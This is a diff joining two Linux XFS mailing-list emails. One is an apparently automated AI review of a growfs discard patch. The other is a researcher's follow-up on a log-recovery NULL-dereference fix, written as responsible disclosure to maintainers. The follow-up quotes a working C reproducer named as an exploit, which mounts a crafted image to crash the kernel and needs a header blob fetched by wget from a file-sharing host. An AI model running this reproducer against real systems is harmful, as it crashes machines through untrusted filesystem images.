@@ -1,55 +1,101 @@
-Authentication-Results: smtp.subspace.kernel.org; arc=none smtp.remote-ip=100.103.45.18
-ARC-Seal: i=1; d=subspace.kernel.org; s=arc20261015; a=rsa-sha256; cv=none;
-	t=1798405724;
-	b=r54r34Me8HFsWj4XaG0CBS7QX6YcPjHMpcwm8sTtWnWyWQ/X3f+3z8qwp6OX4DMk/pNN
-	 hw3jjh/Q2nDYnSP72OHFAvu6qhDfSFzg4D0DGuKiEPPtz254JUxidP+dVmxPLf6r3DZ+h
-	 Amp/Gs4JJJutN6XXgo4z0Z3DmE2akvWPMx47UPZurtWgWwZBjzOXJhd8PYVKy1dG49w3M
-	 uyz0fe/Ma/IMyC9UX+mG8ra4BKHdBAWoAkHk6KJptCR19DYbB03oa6ItaeDj7ZNu3gb/e
-	 aJHfo1NtjMN5+pvPV9hPJSfb7UWysv/QYNm9v+lWkdC7DqPjJ0lWAN4DM77wiT+VsFQ==
-ARC-Message-Signature: i=1; d=subspace.kernel.org; s=arc20261015;
-	a=rsa-sha256; c=relaxed/relaxed; t=1798405724;
-	h=Received:DKIM-Signature:Message-ID:From:Subject:Reply-To:To:
-	 In-Reply-To:References:Content-Type:Content-Transfer-Encoding:
-	 MIME-Version:Date;
-	bh=ziIzHtsiuGOyjmRhi2S8LBmOM6O8/OBdNyXMEMxTukw=;
-	b=uDa1UpS/dWeUUsURD9DYfNwTuOlnxPLoOPaewVi2rvYDfZgDTnE9gugqzNUvzTxM4CPK
-	 2LDF+xragA+8Zdte9lwcRFzSF5LmdUhHyFLgfgbHYeYD//BHuW0BO/mBwJlzQkQLCLt6V
-	 2UwrKQ/D6u4uX4kI0GfBcZp7lQcU65IIUEv8yo+cn/AWtdhSAALR1zmMUEFH31UgCSfGW
-	 ffAsQRowPzvaq+m5gf/RLn2zpNLAVm4iYxScro/ZNFalLco3E+Guhex5r2GARiKkoNyA3
-	 Rv8fdefX7ZBV/A2kCaoRlFEGGwqjw6T1n3rtx1eFjfh29kpuOZiCOexybQqa/2FWUDg==
-ARC-Authentication-Results: i=1; smtp.subspace.kernel.org; 
-	dkim=pass header.d=kernel.org header.i=@kernel.org header.a=rsa-sha256 header.s=k20260515 header.b=nj+Jdf3t;
-	arc=none smtp.remote-ip=100.103.45.18
-Received: from smtp.kernel.org (quasi.space.kernel.org [100.103.45.18])
-	(using TLSv1.3 with cipher TLS_AES_256_GCM_SHA384 (256/256 bits)
-	 key-exchange X25519 server-signature ECDSA (prime256v1))
+Authentication-Results: smtp.subspace.kernel.org; arc=pass header.oldest-pass=0 smtp.remote-ip=209.85.210.176
+ARC-Seal: i=2; d=subspace.kernel.org; s=arc20261015; a=rsa-sha256; cv=pass;
+	t=1798418603;
+	b=m7Ttj42mJUgySEir1tuw+0JJnjdLIwbeaXTPepxN9pdzoHBz2b0dUtdlLVoDNy+TNZbw
+	 ai8TaMNMj7KdqNmYCO43T8EM5P4/BV4mqNcV8q3kLVh9fL4pCOabh5FWtF/NGQlsJW7Ky
+	 IugSk1/WJM6BRBjfaelCGUUD00fXhYlydvkoPMzxXCtmOsHSjylHbbgCSjacwXUXPTFgJ
+	 6xIvD4gTk4vv0N+lgXbiT82o2QOOrJ+ZWtuxoNEt66E4lvwv6JFI6YIxDDP1Z1Lxvw7Wp
+	 iM2/9Ta7Lu95LIVDJ0JlN96CeG8dwxWXiBjBBdh4xULmUwZMlwVxyXcPBHCYqmSlm1Q==
+ARC-Message-Signature: i=2; d=subspace.kernel.org; s=arc20261015;
+	a=rsa-sha256; c=relaxed/relaxed; t=1798418603;
+	h=DMARC-Filter:Received:DKIM-Signature:X-Google-DKIM-Signature:
+	 X-Forwarded-Encrypted:X-Gm-Message-State:X-Gm-Gg:X-Received:
+	 MIME-Version:References:In-Reply-To:From:Date:X-Gm-Features:
+	 Message-ID:Subject:To:Cc:Content-Type:Content-Transfer-Encoding;
+	bh=HJ2uh2fMWWcvZAfTW892RGLJIYeui9zM0bQ2sCNfyGk=;
+	b=Muphoh321nc9N+Mj2Y/KdXpcm9kNbiteCkjpau8gabV/n5Gw+PJZpTI0OgeifG+S1zK/
+	 R3iD1wG6/59asusdTLVoeR73lWFjJUaxcLaQlvkP3Tt+uABPK9bXSFmNZWi6eUUlBfnEA
+	 r7795ULANxoqsm7hXuAcuV5OKwc+3CPhzGHpC5SkJm0vCrew4OvQqxWGorBGPTb74ZQT8
+	 nK4Qr76doN/GT88xJS4m6uuoZz61YgOparMO27Y8FtF76nhObEVEO2yAeaNaf2abeUpIZ
+	 aVYPvUF9Ll7CIpsVP/X9USLE1DCX3aXsLLX1AHdzW9XRkgn6qMmHdxJ8q1aaZt2Vp+A==
+ARC-Authentication-Results: i=2; smtp.subspace.kernel.org; 
+	dmarc=pass header.from=asu.edu;
+	spf=pass smtp.mailfrom=asu.edu;
+	dkim=pass header.d=asu.edu header.i=@asu.edu header.a=rsa-sha256 header.s=google header.b=QFZidaHz;
+	arc=pass header.oldest-pass=0 smtp.remote-ip=209.85.210.176
+Received: from mail-pf1-f176.google.com (mail-pf1-f176.google.com [209.85.210.176])
+	(using TLSv1.3 with cipher TLS_AES_128_GCM_SHA256 (128/128 bits)
+	 key-exchange X25519 server-signature ECDSA (prime256v1) server-digest SHA256)
 	(No client certificate requested)
-	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 6FD9F606A31F
-	for <linux-xfs@vger.kernel.org>; Sun, 27 Dec 2026 21:08:44 +0000 (UTC)
+	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 13EDB606A32A
+	for <linux-xfs@vger.kernel.org>; Mon, 28 Dec 2026 00:43:22 +0000 (UTC)
+DMARC-Filter: OpenDMARC Filter v1.4.2 smtp.subspace.kernel.org 13EDB606A32A
+Authentication-Results: smtp.subspace.kernel.org; dmarc=pass (p=none dis=none) header.from=asu.edu
+Authentication-Results: smtp.subspace.kernel.org; spf=pass smtp.mailfrom=asu.edu
 Authentication-Results: smtp.subspace.kernel.org;
-	dkim=pass (2048-bit key) header.d=kernel.org header.i=@kernel.org header.a=rsa-sha256 header.s=k20260515 header.b=nj+Jdf3t
-Received: by smtp.kernel.org (Postfix) with ESMTPSA id F03D21F000D9;
-	Sun, 27 Dec 2026 21:08:43 +0000 (UTC)
-DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed; d=kernel.org;
-	s=k20260515; t=1798405724;
-	bh=ziIzHtsiuGOyjmRhi2S8LBmOM6O8/OBdNyXMEMxTukw=;
-	h=From:Subject:Reply-To:To:In-Reply-To:References:Date;
-	b=nj+Jdf3tNOj1/m/8CvB8O8TjAlO5n2Rh14Mwm7uLFZGIqpqKolbGLo1y0CFFcLWx1
-	 ZO7EkNRdsJK7ZVoqvef2/oNuzY5iTWVqPrcEr06ROB9YWsM6aqJfIMjVy9jf6JW1IN
-	 JCeYsCw26tYrk+oDAiVVhJqyuSMKwGxD85H81VH40NIaypuWqFQFE7D4qLhIgurgGn
-	 aKOObnLWVZTD3t16lsHshTns/u9weVml+P8n4tl235ONV6XKRnUgUGMvdhegBR9oQp
-	 W5qx1tM49kV7VkTxfAny9nqm21Sap/yjI6qTwsFWuKbC3BYJhpBdYiJQqek++/wnfE
-	 0CKQWXDP+CTlA==
-Message-ID: <sashiko-outbox-289801@kernel.org>
-From: sashiko-bot@kernel.org
-Subject: Re: [PATCH 2/2] xfs: discard device range before growfs
-Reply-To: sashiko-reviews@lists.linux.dev
-To: "Eric Sandeen" <sandeen@redhat.com>, linux-xfs@vger.kernel.org
-In-Reply-To: <20261227205522.1136213-3-sandeen@redhat.com>
-References: <20261227205522.1136213-1-sandeen@redhat.com>
- <20261227205522.1136213-3-sandeen@redhat.com>
-Content-Type: text/plain; charset=utf-8
-Content-Transfer-Encoding: quoted-printable
+	dkim=pass (2048-bit key, unprotected) header.d=asu.edu header.i=@asu.edu header.a=rsa-sha256 header.s=google header.b=QFZidaHz
+Received: by mail-pf1-f176.google.com with SMTP id d2e1a72fcca58-8f24950ad78so1941587b3a.0
+        for <linux-xfs@vger.kernel.org>; Sun, 27 Dec 2026 16:43:22 -0800 (PST)
+ARC-Seal: i=1; a=rsa-sha256; t=1798418602; cv=none;
+        d=google.com; s=arc-20260327;
+        b=k5K8POHbuPQimZ8akw4sSScVDl4J4MCeQghzVkQPXX1cCfLy/UFgextrxIIxpKG3pi
+         a5ooGEmke+4MosnpSV49sii5Fhq65WxHV9WNUD87yZ+sUs3MxUuZGiNZO4n1WiFG9k3+
+         S21VHT3rhgQviuKuujp63z3OhxgZdUc4OV0VpTPVydvXOyYAzVGuAHsJBaHqoEgZcAJx
+         J7RsYo0mvsRamk+sph7/3rIIP5aECGeNiP7HudRew5kzNDyWp6uBpfF2SminN5N60eFj
+         +tUXj6JQjKhtUigzara2fUPHvUgzhDPIH3QO23TqWDSvNfbVBGMwMsUzUhIE/ooAIxWR
+         0AIQ==
+ARC-Message-Signature: i=1; a=rsa-sha256; c=relaxed/relaxed; d=google.com; s=arc-20260327;
+        h=content-transfer-encoding:cc:to:subject:message-id:date:from
+         :in-reply-to:references:mime-version:dkim-signature;
+        bh=HJ2uh2fMWWcvZAfTW892RGLJIYeui9zM0bQ2sCNfyGk=;
+        fh=BXV2aCx7eAF6NJv1Rx4oxt7oCpOw5JgPeAWNCPPlQnU=;
+        b=jeXAONRPHJhqDajcpk6E/F+cVGzHRXaXJdFTT3hih3uj8Pcp1zOnBuokn0nBUyCsiS
+         pmVuQpDL6oxL6Uv0pgCPo1PlUFtPaqPuXRiNyOeP448e7eFlzz/+YGsqKHEd1pbFGrk/
+         ZNDT6BnlrsrUIlSKLJnxWPNLOXHa9bGc4DBhyB01uFc6IOOM3GKvqNWUPciiHJ89EHqD
+         BfAtkQFmCThMImsSk0MCfHd6drsaf8k8S3Lxs8XHTah5ejKzPCXfnni7yjvIDeI7z+hf
+         P6lGJXzjxZYEflPKVOzECUorJHyzabz/12XVMvMdRtORTnANc9arFwG9Yro5YumAa2zM
+         kyHQ==;
+        darn=vger.kernel.org
+ARC-Authentication-Results: i=1; mx.google.com; arc=none
+DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
+        d=asu.edu; s=google; t=1798418602; x=1799023402; darn=vger.kernel.org;
+        h=content-transfer-encoding:content-type:cc:to:subject:message-id
+         :date:from:in-reply-to:references:mime-version:from:to:cc:subject
+         :date:message-id:reply-to:content-type;
+        bh=HJ2uh2fMWWcvZAfTW892RGLJIYeui9zM0bQ2sCNfyGk=;
+        b=QFZidaHzeU/tDsLL3kxRlrYDMIHpmvaoASpBj0F3eDAbAsbQ6Fp4Tx8T14B4wAA+2c
+         awKjOZkk7XXjP3t6q79jAFaCc2bxL1+yi6Ah7JSQyQHAASkopGOBV2r04u0b/Gwx+ZR5
+         2zVdyl1hqap5PhQg0d3IOUkKy+I63isiwUuFWmHbrhXdjhwZ8mdxuduxCMaqmNZNez/9
+         ZfuPwzGUlpbz1VTYHmumOIBZFmFHyrom+TqAaxTvqjq5U3J7AwXCsNUY2V1RcZDCoA0g
+         ryv1Z+cgGnJvIy6afb6hctakaCYvfqesf+lc1zXB/WjZe6KvTx4B0rcEFmcSBGWqH/xP
+         Q/Uw==
+X-Google-DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
+        d=1e100.net; s=20260707; t=1798418602; x=1799023402;
+        h=content-transfer-encoding:content-type:cc:to:subject:message-id
+         :date:from:in-reply-to:references:mime-version:x-gm-gg
+         :x-gm-message-state:from:to:cc:subject:date:message-id:reply-to
+         :content-type;
+        bh=HJ2uh2fMWWcvZAfTW892RGLJIYeui9zM0bQ2sCNfyGk=;
+        b=FC+a93bHijpjPh6i41pelxbi+mmDhM1tJtsbCTQYHuGqrl6r0AFjkR5ULS3aGiY8Kp
+         dIyim8lLeLv9Q5rYaDImJKTh+VNFO1HaR2XsXESODrf+BIW9xKq21+VcPuFVW/gkj3ty
+         EO8ANOeZr1RedrrbrYAkvAq4yqvQvd9/SqLDa7FQVrxL4lWehsE8uia/HoLZyi3Te4b1
+         Xu5+mI+CmASKiXHqu2GnwtQs6zclpe5pp3pu9KnqkblBQOKKPuz7tESF/LNunHhcqJ6c
+         8nC3zNsFoGvOSJ+wlxTzv+4wyPKEFDo/VT0hPooD02iB+qu++exlxR1lpeOLk3rQuGlx
+         hixw==
+X-Forwarded-Encrypted: i=1; AL+hErFX7dRfEMxdRTMHYNNg2hJ+amaTsaY2jcfQe8oik1BgrmyVNQ6ZKTQFu5iEjG9JRgAl+xzciUjFD1w=@vger.kernel.org
+X-Gm-Message-State: AB4q+uEwzSEK9vuSCRcvXqQbsQHrB93yFZxMhLq0xY0V+d9pdqs70tbC
+	AEuTN7OO3kpLuoet5tNV8OeLFOwgVVGcAYjv2yYoa9SMrT2VVbvrm7D0bekD/Ml1RCPDAQezk/q
+	dykWI94fHp22yCPkbfv5CohQ6bp6J4icbuKfSD+8c
+X-Gm-Gg: AZFdTZffyo0YlyLXVhWuchGa+8UlwSiz9nGLtTFx8EMhvzuc6NLUZjVK6hj99EQMgbq
+	pT1stCGXG/P81xYDHxdr+yyl4Pf399xNBjWbs+WnZhUsrRngFmAJ6DKrY3iEmUYIRD3/iYBbnvc
+	rg39DSsc8HoqPMYqEVt2+Kn9jk8W6KjAwJv6R74upCBSTgXygRt/uIBeMwZA8Rgde/9qIoQwvam
+	JutBL95qXHkHxscLRBv5kiaTgOmCXaKeo3Rgas2HCesodKaLIpvF0Avrd2N25pE/6fV8ZB4K70o
+	+jcU9ZNI1/pOnLovTrXe5QwlWWpPNn3AIM4GMHprO9klOmhvcMhnOUd7gUpE0wjNWPydOB1O9OO
+	7QcDjHUS+4rsJBZQ1RcU05iYQ6MrizUWbeN1GdeVvbwapU5CM709HLJB2hyfjjiY1pn5XTfd3pq
+	u+JybyzZtQR/PTxyKP1Xj9McrkxNgNONAS9A==
+X-Received: by 2002:a17:90b:560d:b0:3bc:c13:ebce with SMTP id
+ 98e67ed59e1d1-3bc0c13ed26mr9731021a91.57.1798418602262; Sun, 27 Dec 2026
+ 16:43:22 -0800 (PST)
 X-Mailing-List: linux-xfs@vger.kernel.org
 List-Id: <linux-xfs.vger.kernel.org>
 List-Post: <mailto:linux-xfs@vger.kernel.org>
@@ -59,272 +105,162 @@ List-Unsubscribe: <mailto:linux-xfs+unsubscribe@vger.kernel.org>
 List-Owner: <mailto:linux-xfs+owner@vger.kernel.org>
 Precedence: list
 MIME-Version: 1.0
-Date: Sun, 27 Dec 2026 21:08:43 +0000
+References: <20260712220854.3131445-1-xmei5@asu.edu> <alSr3bJ8yow3ID9K@infradead.org>
+ <CAPpSM+QN-6pgBYLfyYVmBr1b1gXsuOgTci-4V8qwd4wewzf4Mw@mail.gmail.com>
+In-Reply-To: <CAPpSM+QN-6pgBYLfyYVmBr1b1gXsuOgTci-4V8qwd4wewzf4Mw@mail.gmail.com>
+From: Xiang Mei <xmei5@asu.edu>
+Date: Sun, 27 Dec 2026 17:43:11 -0700
+X-Gm-Features: Aa3M54oZjKJ53mCS99pfqF7HKAXGUmIL3fKLucu1ZAHMFuCuE-5stIRkhhyfNSY
+Message-ID: <CAPpSM+RhYHhzpjMb2C2wUAdDRrz7GhZgyj2=gET_y5Txd_fLFg@mail.gmail.com>
+Subject: Re: [PATCH] xfs: reject log continuation for a header-only item in recovery
+To: Christoph Hellwig <hch@infradead.org>
+Cc: Carlos Maiolino <cem@kernel.org>, linux-xfs@vger.kernel.org, linux-kernel@vger.kernel.org, 
+	bestswngs@gmail.com
+Content-Type: text/plain; charset="UTF-8"
+Content-Transfer-Encoding: quoted-printable
 
-Thank you for your contribution! Sashiko AI review found 8 potential
-issues to consider:
-- [Critical] xfs: xfs_growfs_rt() omits sb_rtstart and zone gaps when
-  discarding
-- [High] xfs: unconditional linear discard on zoned and ZONE_GAPS RT in
-  xfs_growfs_rt()
-- [Medium] xfs: missing bdev_max_discard_sectors() check in
-  xfs_growfs_discard_range()
-- [Medium] xfs: xfs_growfs_discard_range() ignores SIGKILL and commits
-  growfs
-- [Medium] xfs: unaligned 128 MiB chunks in xfs_growfs_discard_range()
-  drop discards
-- [Medium] xfs: serialized QD=3D1 128 MiB discard loop amplifies growfs
-  latency and stalls
-- [Medium] xfs: xfs_growfs_data_private() discards while holding
-  transaction and perags
-- [Medium] xfs: growfs holds m_growlock and freeze write ref across slow
-  discard
---
+On Tue, Jul 14, 2026 at 6:02=E2=80=AFPM Xiang Mei <xmei5@asu.edu> wrote:
+>
+> On Mon, Jul 13, 2026 at 2:12=E2=80=AFAM Christoph Hellwig <hch@infradead.=
+org> wrote:
+> >
+> > On Sun, Jul 12, 2026 at 03:08:54PM -0700, Xiang Mei wrote:
+> > > On an XLOG_WAS_CONT_TRANS op, xlog_recover_add_to_cont_trans() extend=
+s the
+> > > tail item's last region via item->ri_buf[item->ri_cnt-1] without chec=
+king
+> > > that the item has one. A header-only item, created by
+> > > xlog_recover_add_to_trans() when a transaction's first op is a bare
+> > > sizeof(struct xfs_trans_header) op carrying XFS_TRANS_HEADER_MAGIC, s=
+its on
+> > > r_itemq with ri_cnt =3D=3D 0 and ri_buf =3D=3D NULL. A crafted log wh=
+ose ops are
+> > > XLOG_START_TRANS, that header op, then XLOG_WAS_CONT_TRANS thus
+> > > dereferences ((struct kvec *)NULL)[-1] and faults during mount(2) log
+> > > recovery of an untrusted XFS image.
+> > >
+> > > A valid XLOG_WAS_CONT_TRANS only follows a region written with
+> > > XLOG_CONTINUE_TRANS, so ri_cnt >=3D 1 always holds for a real log. Re=
+ject the
+> > > ri_cnt =3D=3D 0 case as corruption with -EFSCORRUPTED, which the call=
+er already
+> > > propagates to abort recovery.
+> >
+> > Looks good:
+> >
+> > Reviewed-by: Christoph Hellwig <hch@lst.de>
+> >
+> > Can you share your code to generate these malformed logs?  Because it
+> > would be really useful  to test these conditions regularly in xfstests.=
+.
+> >
+>
+> Of course. Here is some information to reproduce the bug:
+>
+> 1. CONFIGS:
+> ```
+> CONFIG_XFS_FS=3Dy
+> CONFIG_BLK_DEV_LOOP=3Dy
+> CONFIG_BLK_DEV_LOOP_MIN_COUNT=3D0
+> CONFIG_TMPFS=3Dy
+> CONFIG_KASAN=3Dy
+> CONFIG_KASAN_INLINE=3Dy
+> ```
+>
+> 2. Reproducer (gcc ./exp.c -o ./exploit -lpthread -static -lz -w)
+> ```c
+> #define _GNU_SOURCE
+> #include <stdio.h>
+> #include <stdlib.h>
+> #include <string.h>
+> #include <fcntl.h>
+> #include <unistd.h>
+> #include <errno.h>
+> #include <sys/ioctl.h>
+> #include <sys/mount.h>
+> #include <sys/stat.h>
+> #include <sys/types.h>
+> #include <sys/sysmacros.h>
+> #include <linux/loop.h>
+> #include <zlib.h>
+>
+> #include "img_blob.h"
+>
+> #define IMG_PATH  "/tmp/poc.img"
+> #define MNT_PATH  "/tmp/mnt"
+>
+> static void die(const char *m) { perror(m); exit(1); }
+>
+> static void inflate_image(void)
+> {
+>     unsigned char *out =3D malloc(IMG_ORIG_SIZE);
+>     if (!out) die("malloc");
+>
+>     z_stream zs;
+>     memset(&zs, 0, sizeof(zs));
+>     zs.next_in =3D (unsigned char *)img_gz;
+>     zs.avail_in =3D img_gz_len;
+>     zs.next_out =3D out;
+>     zs.avail_out =3D IMG_ORIG_SIZE;
+>
+>     if (inflateInit2(&zs, 15 + 16) !=3D Z_OK) die("inflateInit2");
+>     if (inflate(&zs, Z_FINISH) !=3D Z_STREAM_END) die("inflate");
+>     inflateEnd(&zs);
+>
+>     int fd =3D open(IMG_PATH, O_RDWR | O_CREAT | O_TRUNC, 0644);
+>     if (fd < 0) die("open img");
+>     if (write(fd, out, zs.total_out) !=3D (ssize_t)zs.total_out) die("wri=
+te img");
+>     close(fd);
+>     free(out);
+> }
+>
+> int main(void)
+> {
+>     char loopdev[64];
+>
+>     inflate_image();
+>     mkdir(MNT_PATH, 0755);
+>
+>     int ctl =3D open("/dev/loop-control", O_RDWR);
+>     int devnr =3D ioctl(ctl, LOOP_CTL_GET_FREE);
+>     close(ctl);
+>     snprintf(loopdev, sizeof(loopdev), "/dev/loop%d", devnr);
+>
+>     int filefd =3D open(IMG_PATH, O_RDWR);
+>     if (filefd < 0) die("open img for loop");
+>
+>     int loopfd =3D open(loopdev, O_RDWR);
+>     if (loopfd < 0) die("open loopdev");
+>     if (ioctl(loopfd, LOOP_SET_FD, filefd) < 0) die("LOOP_SET_FD");
+>     close(filefd);
+>
+>     mount(loopdev, MNT_PATH, "xfs", 0, "");
+>
+>     umount(MNT_PATH);
+>     ioctl(loopfd, LOOP_CLR_FD, 0);
+>     close(loopfd);
+>     return 0;
+> }
+>
+> ```
+>
+> Please compile after `wget https://filebin.net/68g43o706i6a5qw5/img_blob.=
+h`
+> Please tell me if you need more information to reproduce the bug.
+>
+> Xiang
 
-commit 658253eae12c31ecf90682849d063018d8fff860
-Author: Eric Sandeen <sandeen@redhat.com>
+Hi XFS maintainers,
 
-xfs: discard device range before growfs
+Just a gentle follow-up on this patch. I confirmed that the crash is
+still reproducible on the latest XFS upstream, even after Weiming's
+patch landed:
+2094dab19d45 ("xfs: fail recovery on a committed log item with no regions")
+As mentioned earlier, the two patches address different recovery paths
+and are complementary.
 
-This commit adds xfs_growfs_discard_range() to discard newly added device
-sectors in 128 MiB chunks before growing either the data or realtime sectio=
-n.
+Thanks for your time and review! I'd be happy to address them and send
+a revised version if needed.
 
-> diff --git a/fs/xfs/xfs_discard.c b/fs/xfs/xfs_discard.c
-> index cdf660344c281..bc6aaa3b12333 100644
-> --- a/fs/xfs/xfs_discard.c
-> +++ b/fs/xfs/xfs_discard.c
-> @@ -75,6 +75,14 @@
-> =20
->  #define XFS_DISCARD_MAX_EXAMINE	(100)
-> =20
-> +/*
-> + * Chunk size for opportunistic growfs discards.  blkdev_issue_discard()=
- waits
-> + * for the entire range it is given, and discard can be extremely slow o=
-n some
-> + * devices, so bound how long a single call can block before we recheck =
-for a
-> + * pending kill.
-> + */
-> +#define XFS_GROWFS_DISCARD_CHUNK_BB	BTOBB(SZ_128M)
-
-[Severity: Medium]
-Can a fixed 128 MiB chunk size silently drop discards on devices whose
-discard granularity is larger than 128 MiB or does not divide it?
-
-Because each chunk waits in blkdev_issue_discard(), the block layer cannot
-merge across the 128 MiB splits.  On dm-thin pools with a block size above
-128 MiB (up to 1 GiB), process_discard_bio() sees every chunk cover less th=
-an
-one block and drops 100% of discards.
-
-On MD RAID5/6 arrays whose stripe width does not divide 128 MiB, or when
-start is unaligned, stripes straddling each split remain undiscarded.
-Aligning chunks to bdev_discard_granularity() and bdev_discard_alignment()
-(like bio_discard_limit()) would avoid dropping them.
-
-[ ... ]
-
-> @@ -894,3 +902,37 @@ xfs_ioc_trim(
->  		return -EFAULT;
->  	return 0;
->  }
-> +
-> +/*
-> + * Opportunistically discard a device range we're about to growfs into.
-> + * We do this in chunks, so that the operation is killable on a very slow
-> + * device.
-> + *
-> + * @start and @len are both in units of basic blocks.
-> + */
-> +void
-> +xfs_growfs_discard_range(
-> +	struct xfs_buftarg	*btp,
-> +	xfs_daddr_t		start,
-> +	uint64_t		len)
-> +{
-> +	xfs_info(btp->bt_mount,
-> +		"discarding sectors %llu through %llu before growfs",
-> +		(unsigned long long)start,
-> +		(unsigned long long)start + len - 1);
-> +
-> +	while (len > 0) {
-> +		uint64_t chunk;
-> +
-> +		chunk =3D min_t(uint64_t, len, XFS_GROWFS_DISCARD_CHUNK_BB);
-> +
-> +		if (fatal_signal_pending(current))
-> +			break;
-
-[Severity: Medium]
-Should breaking on fatal_signal_pending() return -EINTR so callers abort the
-growfs?
-
-Because xfs_growfs_discard_range() returns void, killing xfs_growfs during a
-slow discard skips discarding the rest of the range and then proceeds to
-format new AG headers or RTGs, commit the grow, and rewrite all secondary
-superblocks for a dying process.
-
-Returning -EINTR on a fatal signal (while still returning 0 on device disca=
-rd
-errors) would let callers cancel cleanly before modifying on-disk metadata.
-
-> +		if (blkdev_issue_discard(btp->bt_bdev, start, chunk, GFP_NOFS))
-> +			break;
-> +
-> +		start +=3D chunk;
-> +		len -=3D chunk;
-> +		cond_resched();
-> +	}
-> +}
-
-[Severity: Medium]
-Does this need a bdev_max_discard_sectors(btp->bt_bdev) check before logging
-and entering the loop?
-
-When discard is unsupported or discard_max_bytes is set to 0,
-blkdev_issue_discard() still allocates and submits a discard bio per chunk
-and converts the -EOPNOTSUPP completion back to 0:
-
-block/blk-lib.c:blkdev_issue_discard() {
-    ...
-	if (bio) {
-		ret =3D submit_bio_wait(bio);
-		if (ret =3D=3D -EOPNOTSUPP)
-			ret =3D 0;
-		bio_put(bio);
-	}
-    ...
-}
-
-As a result, non-discard devices log a false discard message and spin throu=
-gh
-every 128 MiB chunk across the entire grow range instead of returning
-immediately.
-
-[Severity: Medium]
-Will issuing one synchronous 128 MiB blkdev_issue_discard() at a time cause=
- a
-severe latency regression on large high-latency devices?
-
-Devices such as NVMe, cloud block storage, and SAN arrays commonly advertise
-2 GiB to 4 GiB max_discard_sectors.  Waiting synchronously on every 128 MiB
-slice forces 16x to 32x more sequential round trips with no pipelining (unl=
-ike
-blk_ioctl_discard(), which chains bios with bio_chain_and_submit()).
-
-> diff --git a/fs/xfs/xfs_fsops.c b/fs/xfs/xfs_fsops.c
-> index 21114bb6d4ff0..b9db8fb7b02bb 100644
-> --- a/fs/xfs/xfs_fsops.c
-> +++ b/fs/xfs/xfs_fsops.c
-
-[ ... ]
-
-> @@ -161,6 +162,10 @@ xfs_growfs_data_private(
-> =20
->  	last_pag =3D xfs_perag_get(mp, oagcount - 1);
->  	if (delta > 0) {
-> +		/* opportunistically discard the range we grow into */
-> +		xfs_growfs_discard_range(mp->m_ddev_targp,
-> +			XFS_FSB_TO_BB(mp, mp->m_sb.sb_dblocks),
-> +			XFS_FSB_TO_BB(mp, delta));
->  		error =3D xfs_resizefs_init_new_ags(tp, &id, oagcount, nagcount,
->  				delta, last_pag, &lastag_extended);
->  	} else {
-
-[Severity: Medium]
-Should xfs_growfs_discard_range() run before xfs_initialize_perag() and
-xfs_trans_alloc()?
-
-Calling it here holds an open transaction (with permanent log reservation,
-XFS_TRANS_RESERVE emergency blocks, and sb_start_intwrite()) across unbound=
-ed
-synchronous discard I/O.  It also widens the window where uninitialized
-perags are published before bt_nr_sectors is updated on commit:
-
-CPU0                                CPU1
-xfs_growfs_data_private()
-  xfs_initialize_perag()
-  xfs_trans_alloc()
-  xfs_growfs_discard_range()
-                                    xfs_ioc_ag_geometry(new_agno)
-                                      xfs_perag_get()
-                                      xfs_ag_get_geometry()
-                                        ...
-                                          xfs_buf_alloc_map()  <-- WARN_ON(=
-1)
-
-An unprivileged XFS_IOC_AG_GEOMETRY call on a new AG during discard trips
-WARN_ON(1) in xfs_buf_alloc_map() and returns -EFSCORRUPTED, and if growfs
-then unwinds via xfs_free_perag_range() while CPU1 holds a reference,
-xfs_group_free() frees the perag while it is still in use (use-after-free).
-
-[Severity: Medium]
-Can holding mp->m_growlock and mnt_want_write_file() across a slow growfs
-discard stall the rest of the filesystem?
-
-Both xfs_ioc_growfs_data() and xfs_ioc_growfs_rt() hold SB_FREEZE_WRITE and
-mp->m_growlock for the entire discard loop.  A concurrent FIFREEZE sets
-SB_FREEZE_WRITE (blocking all new userspace writes) and waits for discard to
-finish.
-
-Meanwhile, xfs_ioc_setlabel() and __xfs_qm_update_secondary_sb() block
-uninterruptibly on mp->m_growlock and can hit hung-task warnings.  Unlike
-mkfs.xfs -K, there is no per-filesystem opt-out; setting discard_max_bytes =
-to
-zero disables discard for the entire underlying disk.
-
-> diff --git a/fs/xfs/xfs_rtalloc.c b/fs/xfs/xfs_rtalloc.c
-> index 31d90828b4e9e..734bb1929582e 100644
-> --- a/fs/xfs/xfs_rtalloc.c
-> +++ b/fs/xfs/xfs_rtalloc.c
-
-[ ... ]
-
-> @@ -1475,6 +1476,11 @@ xfs_growfs_rt(
->  			goto out_unlock;
->  	}
-> =20
-> +	/* opportunistically discard the range we grow into */
-> +	xfs_growfs_discard_range(mp->m_rtdev_targp,
-> +		XFS_FSB_TO_BB(mp, mp->m_sb.sb_rblocks),
-> +		XFS_FSB_TO_BB(mp, in->newblocks - mp->m_sb.sb_rblocks));
-> +
->  	if (xfs_grow_last_rtg(mp)) {
->  		error =3D xfs_growfs_rtg(mp, old_rgcount - 1, in->newblocks,
->  				in->extsize);
-
-[Severity: Critical]
-Does this discard live data-section or RT-section sectors when sb_rtstart is
-non-zero?
-
-For internal RT sections, xfs_setup_devices() aliases mp->m_rtdev_targp to
-mp->m_ddev_targp, and RT addresses on disk are offset by mp->m_sb.sb_rtstart
-(as done in xfs_rt_check_size() and xfs_rtb_to_daddr()).
-
-Passing XFS_FSB_TO_BB(mp, mp->m_sb.sb_rblocks) without sb_rtstart discards
-live sectors in the data section (starting at sector 0 when sb_rblocks is 0,
-wiping the primary superblock and AG headers) or in the existing RT section.
-When XFS_SB_FEAT_INCOMPAT_ZONE_GAPS is set, linear sb_rblocks also ignores
-inter-group gaps and lands inside existing RT groups.
-
-[Severity: High]
-Should xfs_growfs_rt() skip linear REQ_OP_DISCARD when xfs_has_zoned(mp) is
-set?
-
-On ZONE_GAPS zoned RT volumes (has_daddr_gaps), each RT group occupies
-(1U << g->blklog) physical blocks rather than g->blocks usable blocks, so
-computing the start from sb_rblocks lands inside already-allocated live zon=
-es
-even when sb_rtstart is 0.
-
-On host-managed zoned devices such as NVMe ZNS namespaces that advertise
-NVME_CTRL_ONCS_DSM, max_hw_discard_sectors remains non-zero and
-REQ_OP_DISCARD is sent to sequential-write-required zones, violating the zo=
-ne
-contract (unlike xfs_ioc_trim() and xfs_submit_zone_reset_bio()).
-
---=20
